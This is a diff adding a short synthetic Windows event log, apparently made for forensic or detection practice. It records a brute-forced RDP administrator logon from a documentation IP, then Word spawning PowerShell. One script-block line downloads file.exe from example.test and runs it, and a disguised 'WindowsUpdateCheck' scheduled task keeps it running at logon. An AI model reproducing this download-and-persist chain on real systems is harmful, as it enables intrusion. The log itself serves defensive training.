@@ -1,0 +1,17 @@
+2026-09-06 19:00:01 EventID=4624 LogonType=2 Account=MHMD SourceIP=LOCAL
+2026-09-06 19:03:14 EventID=4688 Account=MHMD Parent=explorer.exe Process=chrome.exe
+2026-09-06 19:05:27 EventID=4688 Account=MHMD Parent=explorer.exe Process=notepad.exe
+2026-09-06 19:10:02 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:08 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:13 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:18 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:24 EventID=4625 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:10:31 EventID=4624 LogonType=10 Account=administrator SourceIP=203.0.113.50
+2026-09-06 19:11:02 EventID=4688 Account=administrator Parent=explorer.exe Process=WINWORD.EXE
+2026-09-06 19:11:18 EventID=4688 Account=administrator Parent=WINWORD.EXE Process=powershell.exe
+2026-09-06 19:11:20 EventID=4104 Account=administrator ScriptBlock="Invoke-WebRequest http://example.test/file.exe -OutFile C:\Users\Public\file.exe"
+2026-09-06 19:11:29 EventID=4688 Account=administrator Parent=powershell.exe Process=C:\Users\Public\file.exe
+2026-09-06 19:12:07 EventID=4698 Account=administrator TaskName=WindowsUpdateCheck Program=C:\Users\Public\file.exe Trigger=AtLogon
+2026-09-06 19:20:03 EventID=4624 LogonType=3 Account=backupsvc SourceIP=192.168.1.20
+2026-09-06 19:21:44 EventID=4688 Account=backupsvc Parent=services.exe Process=backup.exe
+2026-09-06 19:30:05 EventID=4624 LogonType=2 Account=MHMD SourceIP=LOCAL
